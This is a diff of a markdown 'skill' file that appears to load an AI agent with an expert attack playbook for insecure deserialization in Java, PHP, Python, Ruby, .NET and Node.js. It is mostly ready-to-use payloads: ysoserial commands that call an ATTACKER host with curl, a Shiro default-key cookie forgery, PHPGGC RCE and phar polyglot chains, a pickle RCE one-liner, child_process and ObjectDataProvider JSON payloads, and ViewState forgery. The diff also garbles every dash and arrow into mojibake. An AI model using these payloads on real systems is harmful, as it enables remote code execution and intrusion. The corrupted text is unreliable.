@@ -1,23 +1,24 @@
----
+﻿---
 name: deserialization-insecure
+cwe: [CWE-502]
 description: >-
   Insecure deserialization playbook. Use when Java, PHP, or Python applications deserialize untrusted data via ObjectInputStream, unserialize, pickle, or similar mechanisms that may lead to RCE, file access, or privilege escalation.
 ---
 
-# SKILL: Insecure Deserialization — Expert Attack Playbook
+# SKILL: Insecure Deserialization â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Expert deserialization techniques across Java, PHP, and Python. Covers gadget chain selection, traffic fingerprinting, tool usage (ysoserial, PHPGGC), Shiro/WebLogic/Commons Collections specifics, Phar deserialization, and Python pickle abuse. Base models often miss the distinction between finding the sink and finding a usable gadget chain.
 
 ## 0. RELATED ROUTING
 
-- [jndi-injection](../jndi-injection/SKILL.md) when deserialization leads to JNDI lookup (e.g., post-JDK 8u191 bypass via LDAP → deserialization)
+- [jndi-injection](../jndi-injection/SKILL.md) when deserialization leads to JNDI lookup (e.g., post-JDK 8u191 bypass via LDAP â†’ deserialization)
 - [unauthorized-access-common-services](../unauthorized-access-common-services/SKILL.md) when the deserialization endpoint is an exposed management service (RMI Registry, T3, AJP)
-- [ghost-bits-cast-attack](../ghost-bits-cast-attack/SKILL.md) when a WAF blocks your BCEL ClassLoader or Fastjson `@type` payload — Ghost Bits wraps each bytecode byte in a Unicode char whose low 8 bits match, yielding a payload the WAF cannot fingerprint
+- [ghost-bits-cast-attack](../ghost-bits-cast-attack/SKILL.md) when a WAF blocks your BCEL ClassLoader or Fastjson `@type` payload â€” Ghost Bits wraps each bytecode byte in a Unicode char whose low 8 bits match, yielding a payload the WAF cannot fingerprint
 
 ### Advanced Reference
 
 Also load [JAVA_GADGET_CHAINS.md](./JAVA_GADGET_CHAINS.md) when you need:
-- Java gadget chain version compatibility matrix (CommonsCollections 1–7, CommonsBeanutils, Spring, JDK-only, Groovy, Hibernate, ROME, C3P0, etc.)
+- Java gadget chain version compatibility matrix (CommonsCollections 1â€“7, CommonsBeanutils, Spring, JDK-only, Groovy, Hibernate, ROME, C3P0, etc.)
 - SnakeYAML gadget (ScriptEngineManager/URLClassLoader) with exploit JAR structure
 - Hessian/Kryo/Avro/XStream deserialization patterns and traffic fingerprints
 - .NET ViewState deserialization (machineKey requirement, ViewState forgery with ysoserial.net, Blacklist3r)
@@ -26,7 +27,7 @@ Also load [JAVA_GADGET_CHAINS.md](./JAVA_GADGET_CHAINS.md) when you need:
 
 ---
 
-## 1. TRAFFIC FINGERPRINTING — IS IT DESERIALIZATION?
+## 1. TRAFFIC FINGERPRINTING â€” IS IT DESERIALIZATION?
 
 ### Java Serialized Objects
 
@@ -55,9 +56,9 @@ Also load [JAVA_GADGET_CHAINS.md](./JAVA_GADGET_CHAINS.md) when you need:
 
 ---
 
-## 2. JAVA — GADGET CHAINS AND TOOLS
+## 2. JAVA â€” GADGET CHAINS AND TOOLS
 
-### ysoserial — Primary Tool
+### ysoserial â€” Primary Tool
 
 ```bash
 # Generate payload (example: CommonsCollections1 chain with command)
@@ -67,18 +68,18 @@ java -jar ysoserial.jar CommonsCollections1 "curl http://ATTACKER/pwned" > paylo
 java -jar ysoserial.jar CommonsCollections1 "id" | base64 -w0
 
 # Common chains to try (ordered by frequency of vulnerable dependency):
-# CommonsCollections1-7  — Apache Commons Collections 3.x / 4.x
-# Spring1, Spring2       — Spring Framework
-# Groovy1               — Groovy
-# Hibernate1            — Hibernate
-# JBossInterceptors1    — JBoss
-# Jdk7u21               — JDK 7u21 (no extra dependency)
-# URLDNS                — DNS-only confirmation (no RCE, works everywhere)
+# CommonsCollections1-7  â€” Apache Commons Collections 3.x / 4.x
+# Spring1, Spring2       â€” Spring Framework
+# Groovy1               â€” Groovy
+# Hibernate1            â€” Hibernate
+# JBossInterceptors1    â€” JBoss
+# Jdk7u21               â€” JDK 7u21 (no extra dependency)
+# URLDNS                â€” DNS-only confirmation (no RCE, works everywhere)
 ```
 
-### URLDNS — Safe Confirmation Probe
+### URLDNS â€” Safe Confirmation Probe
 
-URLDNS triggers a DNS lookup without RCE — safe for confirming deserialization without damage:
+URLDNS triggers a DNS lookup without RCE â€” safe for confirming deserialization without damage:
 
 ```bash
 java -jar ysoserial.jar URLDNS "http://UNIQUE_TOKEN.burpcollaborator.net" > probe.bin
@@ -86,13 +87,13 @@ java -jar ysoserial.jar URLDNS "http://UNIQUE_TOKEN.burpcollaborator.net" > prob
 
 DNS hit on collaborator = confirmed deserialization. Then escalate to RCE chains.
 
-### Commons Collections — The Classic Chain
+### Commons Collections â€” The Classic Chain
 
 The vulnerability exists when `org.apache.commons.collections` (3.x) is on the classpath and the application calls `readObject()` on untrusted data.
 
-Key classes in the chain: `InvokerTransformer` → `ChainedTransformer` → `TransformedMap` → triggers `Runtime.exec()` during deserialization.
+Key classes in the chain: `InvokerTransformer` â†’ `ChainedTransformer` â†’ `TransformedMap` â†’ triggers `Runtime.exec()` during deserialization.
 
-### Apache Shiro — rememberMe Deserialization
+### Apache Shiro â€” rememberMe Deserialization
 
 Shiro uses AES-CBC to encrypt serialized Java objects in the `rememberMe` cookie.
 
@@ -108,10 +109,10 @@ Z3VucwAAAAAAAAAAAAAAAA==
 1. Detect: response sets `rememberMe=deleteMe` cookie on invalid session
 2. Generate ysoserial payload (CommonsCollections6 recommended for broad compat)
 3. AES-CBC encrypt with known key + random IV
-4. Base64-encode → set as `rememberMe` cookie value
-5. Send request → server decrypts → deserializes → RCE
+4. Base64-encode â†’ set as `rememberMe` cookie value
+5. Send request â†’ server decrypts â†’ deserializes â†’ RCE
 
-**DNSLog confirmation** (before full RCE): use URLDNS chain → `java -jar ysoserial.jar URLDNS "http://xxx.dnslog.cn"` → encrypt → set cookie → check DNSLog for hit.
+**DNSLog confirmation** (before full RCE): use URLDNS chain â†’ `java -jar ysoserial.jar URLDNS "http://xxx.dnslog.cn"` â†’ encrypt â†’ set cookie â†’ check DNSLog for hit.
 
 **Post-fix (random key)**: Key may still leak via padding oracle, or another CVE (SHIRO-721).
 
@@ -123,7 +124,7 @@ Multiple vectors:
 - **IIOP protocol**: alternative to T3
 
 ```bash
-# T3 probe — check if T3 is exposed:
+# T3 probe â€” check if T3 is exposed:
 nmap -sV -p 7001 TARGET
 # Look for: "T3" or "WebLogic" in service banner
 ```
@@ -147,21 +148,21 @@ java -cp ysoserial.jar ysoserial.exploit.RMIRegistryExploit TARGET 1099 CommonsC
 | < 8u121 | RMI/LDAP remote class loading works |
 | 8u121-8u190 | `trustURLCodebase=false` for RMI; LDAP still works |
 | >= 8u191 | Both RMI and LDAP remote class loading blocked |
-| >= 8u191 bypass | Use LDAP → return serialized gadget object (not remote class) |
+| >= 8u191 bypass | Use LDAP â†’ return serialized gadget object (not remote class) |
 
 ---
 
-## 3. PHP — unserialize AND PHAR
+## 3. PHP â€” unserialize AND PHAR
 
 ### Magic Method Chain
 
 PHP deserialization triggers magic methods in order:
 
 ```
-__wakeup()  → called immediately on unserialize()
-__destruct() → called when object is garbage-collected
-__toString() → called when object is used as string
-__call()     → called for inaccessible methods
+__wakeup()  â†’ called immediately on unserialize()
+__destruct() â†’ called when object is garbage-collected
+__toString() â†’ called when object is used as string
+__call()     â†’ called for inaccessible methods
 ```
 
 **Attack**: craft a serialized object whose `__destruct()` or `__wakeup()` triggers dangerous operations (file write, SQL query, command execution, SSRF).
@@ -181,7 +182,7 @@ phpMyAdmin `PMA_Config` class reads arbitrary files via `source` property:
 action=test&configuration=O:10:"PMA_Config":1:{s:6:"source";s:11:"/etc/passwd";}
 ```
 
-### PHPGGC — PHP Gadget Chain Generator
+### PHPGGC â€” PHP Gadget Chain Generator
 
 ```bash
 # List available chains:
@@ -201,7 +202,7 @@ phpggc Laravel/RCE1 system id
 
 ### Phar Deserialization
 
-Phar archives contain serialized metadata. Any file operation on a `phar://` URI triggers deserialization — even when `unserialize()` is never directly called.
+Phar archives contain serialized metadata. Any file operation on a `phar://` URI triggers deserialization â€” even when `unserialize()` is never directly called.
 
 **Triggering functions** (partial list):
 ```
@@ -214,7 +215,7 @@ include()        require()              getimagesize()
 **Attack flow**:
 1. Upload a valid file (e.g., JPEG with phar polyglot)
 2. Trigger file operation: `file_exists("phar://uploads/avatar.jpg")`
-3. PHP deserializes phar metadata → gadget chain executes
+3. PHP deserializes phar metadata â†’ gadget chain executes
 
 ```bash
 # Generate phar with PHPGGC:
@@ -223,7 +224,7 @@ phpggc -p phar -o exploit.phar Monolog/RCE1 system id
 
 ---
 
-## 4. PYTHON — PICKLE
+## 4. PYTHON â€” PICKLE
 
 ### __reduce__ Method
 
@@ -272,7 +273,7 @@ class RestrictedUnpickler(pickle.Unpickler):
         raise pickle.UnpicklingError(f"forbidden: {module}.{name}")
 ```
 
-If `safe_builtins` includes `eval`, `exec`, or `__import__` → still exploitable.
+If `safe_builtins` includes `eval`, `exec`, or `__import__` â†’ still exploitable.
 
 ---
 
@@ -280,24 +281,24 @@ If `safe_builtins` includes `eval`, `exec`, or `__import__` → still exploitabl
 
 ```
 Found binary blob or encoded object in request/cookie?
-├── Java signature (ac ed / rO0AB)?
-│   ├── Use URLDNS probe for safe confirmation
-│   ├── Identify libraries (error messages, known product)
-│   └── Try ysoserial chains matching identified libraries
-│
-├── PHP signature (O:N:"...)?
-│   ├── Identify framework (Laravel, Symfony, WordPress)
-│   ├── Try PHPGGC chains for that framework
-│   └── Check for phar:// wrapper in file operations
-│
-├── Python (opaque binary, base64 blob)?
-│   ├── Try pickle payload with DNS callback
-│   └── Check if PyYAML unsafe load is used
-│
-└── Not sure?
-    ├── Try URLDNS payload (Java) — check DNS
-    ├── Try PHP serialized test string
-    └── Monitor error messages for class loading failures
+â”œâ”€â”€ Java signature (ac ed / rO0AB)?
+â”‚   â”œâ”€â”€ Use URLDNS probe for safe confirmation
+â”‚   â”œâ”€â”€ Identify libraries (error messages, known product)
+â”‚   â””â”€â”€ Try ysoserial chains matching identified libraries
+â”‚
+â”œâ”€â”€ PHP signature (O:N:"...)?
+â”‚   â”œâ”€â”€ Identify framework (Laravel, Symfony, WordPress)
+â”‚   â”œâ”€â”€ Try PHPGGC chains for that framework
+â”‚   â””â”€â”€ Check for phar:// wrapper in file operations
+â”‚
+â”œâ”€â”€ Python (opaque binary, base64 blob)?
+â”‚   â”œâ”€â”€ Try pickle payload with DNS callback
+â”‚   â””â”€â”€ Check if PyYAML unsafe load is used
+â”‚
+â””â”€â”€ Not sure?
+    â”œâ”€â”€ Try URLDNS payload (Java) â€” check DNS
+    â”œâ”€â”€ Try PHP serialized test string
+    â””â”€â”€ Monitor error messages for class loading failures
 ```
 
 ---
@@ -312,22 +313,22 @@ Found binary blob or encoded object in request/cookie?
 
 ---
 
-## 7. QUICK REFERENCE — KEY PAYLOADS
+## 7. QUICK REFERENCE â€” KEY PAYLOADS
 
 ```text
-# Java — URLDNS confirmation
+# Java â€” URLDNS confirmation
 java -jar ysoserial.jar URLDNS "http://TOKEN.collab.net"
 
-# Java — RCE via CommonsCollections
+# Java â€” RCE via CommonsCollections
 java -jar ysoserial.jar CommonsCollections1 "curl http://ATTACKER/pwned"
 
-# PHP — Laravel RCE
+# PHP â€” Laravel RCE
 phpggc Laravel/RCE1 system "id"
 
-# PHP — Phar polyglot
+# PHP â€” Phar polyglot
 phpggc -p phar -o exploit.phar Monolog/RCE1 system "id"
 
-# Python — Pickle RCE
+# Python â€” Pickle RCE
 python3 -c "import pickle,os;print(pickle.dumps(type('X',(),{'__reduce__':lambda s:(os.system,('id',))})()).hex())"
 
 # Shiro default key test
@@ -340,7 +341,7 @@ rememberMe=<AES-CBC(key=kPH+bIxk5D2deZiIxcaaaA==, payload=ysoserial_output)>
 
 ### Ruby Marshal
 
-- `Marshal.load` on untrusted data → RCE
+- `Marshal.load` on untrusted data â†’ RCE
 - Fingerprint: binary data, no common text header
 - Gadget chains exist for various Ruby versions
 - Docker verification: hex payload via `[hex_string].pack("H*")`
@@ -348,8 +349,8 @@ rememberMe=<AES-CBC(key=kPH+bIxk5D2deZiIxcaaaA==, payload=ysoserial_output)>
 ### Ruby YAML (YAML.load)
 
 - `YAML.load` (not `YAML.safe_load`) executes arbitrary Ruby objects
-- **Pre Ruby 2.7.2**: `Gem::Requirement` chain → `git_set: id` / `git_set: sleep 600`
-- **Ruby 2.x-3.x**: `Gem::Installer` → `TarReader` → `Kernel#system` chain (longer, multi-step)
+- **Pre Ruby 2.7.2**: `Gem::Requirement` chain â†’ `git_set: id` / `git_set: sleep 600`
+- **Ruby 2.x-3.x**: `Gem::Installer` â†’ `TarReader` â†’ `Kernel#system` chain (longer, multi-step)
 - Always test: `YAML.load("--- !ruby/object:Gem::Installer\ni: x")` for class instantiation check
 - Payload template:
 
@@ -386,13 +387,13 @@ requirements:
 
 - **NetDataContractSerializer**: similar to BinaryFormatter, full type info in XML
 - **LosFormatter**: used in ViewState, deserializes to `ObjectStateFormatter`
-- **JSON.NET**: `$type` property enables type control → `ObjectDataProvider` + `ExpandedWrapper` chains
+- **JSON.NET**: `$type` property enables type control â†’ `ObjectDataProvider` + `ExpandedWrapper` chains
 
   ```json
   {"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","MethodName":"Start","MethodParameters":{"$type":"System.Collections.ArrayList","$values":["cmd","/c calc"]},"ObjectInstance":{"$type":"System.Diagnostics.Process, System"}}
   ```
 
-- **Tool**: `ysoserial.net` — generate payloads for all .NET formatters
+- **Tool**: `ysoserial.net` â€” generate payloads for all .NET formatters
 
   ```text
   ysoserial.exe -f BinaryFormatter -g TypeConfuseDelegate -c "calc" -o base64
@@ -413,7 +414,7 @@ requirements:
   {"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('COMMAND')}()"}
   ```
 
-- **funcster**: `__js_function` property → `constructor.constructor` to access `process`
+- **funcster**: `__js_function` property â†’ `constructor.constructor` to access `process`
 
   ```json
   {"__js_function":"function(){return global.process.mainModule.require('child_process').execSync('id').toString()}"}
@@ -438,11 +439,11 @@ payload = "\x04\x08..." # hex-encoded gadget chain
 Marshal.load(payload)    # triggers arbitrary code execution
 ```
 
-### YAML.load (Critical — Most Common Ruby Deser Sink)
+### YAML.load (Critical â€” Most Common Ruby Deser Sink)
 ```ruby
 # YAML.load (NOT YAML.safe_load) deserializes arbitrary Ruby objects
 
-# Ruby <= 2.7.2 — Gem::Requirement chain:
+# Ruby <= 2.7.2 â€” Gem::Requirement chain:
 # Triggers via !ruby/object constructor
 ---
 !ruby/object:Gem::Requirement
@@ -453,8 +454,8 @@ requirements:
       current_fetch_uri: !ruby/object:URI::Generic
         path: "| id"
 
-# Ruby 2.x–3.x — Gem::Installer chain:
-# Uses Gem::Installer → Gem::StubSpecification → Kernel#system
+# Ruby 2.xâ€“3.x â€” Gem::Installer chain:
+# Uses Gem::Installer â†’ Gem::StubSpecification â†’ Kernel#system
 ---
 !ruby/hash:Gem::Installer
 i: x
@@ -479,8 +480,8 @@ requirements:
 ```
 
 ### Tools
-- `elttam/ruby-deserialization` — Ruby gadget chain generator
-- `frohoff/ysoserial` inspiration → check Ruby-specific forks
+- `elttam/ruby-deserialization` â€” Ruby gadget chain generator
+- `frohoff/ysoserial` inspiration â†’ check Ruby-specific forks
 
 ---
 
@@ -498,13 +499,13 @@ requirements:
 
 ### BinaryFormatter / LosFormatter
 ```
-# Most dangerous — arbitrary type instantiation
+# Most dangerous â€” arbitrary type instantiation
 # Tool: ysoserial.net
 
 ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -c "calc.exe" -o base64
 ysoserial.exe -g TextFormattingRunProperties -f BinaryFormatter -c "cmd /c whoami > C:\\out.txt" -o base64
 
-# LosFormatter wraps BinaryFormatter — same gadgets work
+# LosFormatter wraps BinaryFormatter â€” same gadgets work
 ysoserial.exe -g TypeConfuseDelegate -f LosFormatter -c "calc.exe" -o base64
 ```
 
@@ -543,7 +544,7 @@ ysoserial.exe -g TypeConfuseDelegate -f LosFormatter -c "calc.exe" -o base64
 Vulnerable when `TypeNameHandling` is set to `Auto`, `Objects`, `Arrays`, or `All`.
 
 ### Tools
-- `pwntester/ysoserial.net` — primary .NET deserialization payload generator
+- `pwntester/ysoserial.net` â€” primary .NET deserialization payload generator
 - Gadget chains: TypeConfuseDelegate, TextFormattingRunProperties, PSObject, ActivitySurrogateSelectorFromFile
 
 ---
@@ -599,7 +600,7 @@ Marshal.load(payload)
 
 ### YAML (CVE-rich surface)
 ```ruby
-# YAML.load is DANGEROUS — equivalent to eval for Ruby objects
+# YAML.load is DANGEROUS â€” equivalent to eval for Ruby objects
 # Safe alternative: YAML.safe_load
 
 # Ruby <= 2.7.2: Gem::Requirement chain
@@ -611,7 +612,7 @@ requirements:
       uri: "| id"
 
 # Ruby 2.x-3.x: Gem::Installer chain (more complex)
-# Triggers: git_set → Kernel#system
+# Triggers: git_set â†’ Kernel#system
 --- !ruby/object:Gem::Installer
 i: x
 # (Full chain available in ysoserial-ruby / blind-ruby-deserialization)
@@ -648,7 +649,7 @@ ysoserial.exe -f BinaryFormatter -g WindowsIdentity -c "calc" -o raw
 # If __VIEWSTATE is not MAC-protected (enableViewStateMac=false):
 ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "cmd /c whoami" --validationalg="SHA1" --validationkey="KNOWN_KEY"
 
-# Leak machineKey from web.config (via LFI/backup) → forge ViewState
+# Leak machineKey from web.config (via LFI/backup) â†’ forge ViewState
 ```
 
 ### XmlSerializer + ObjectDataProvider
@@ -684,8 +685,8 @@ ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "cmd /c whoami" --v
 Vulnerable when `TypeNameHandling != None` in JSON deserialization settings.
 
 ### Tools
-- `pwntester/ysoserial.net` — primary .NET gadget chain generator
-- `NotSoSecure/Blacklist3r` — decrypt/forge ViewState with known machineKey
+- `pwntester/ysoserial.net` â€” primary .NET gadget chain generator
+- `NotSoSecure/Blacklist3r` â€” decrypt/forge ViewState with known machineKey
 
 ---
 
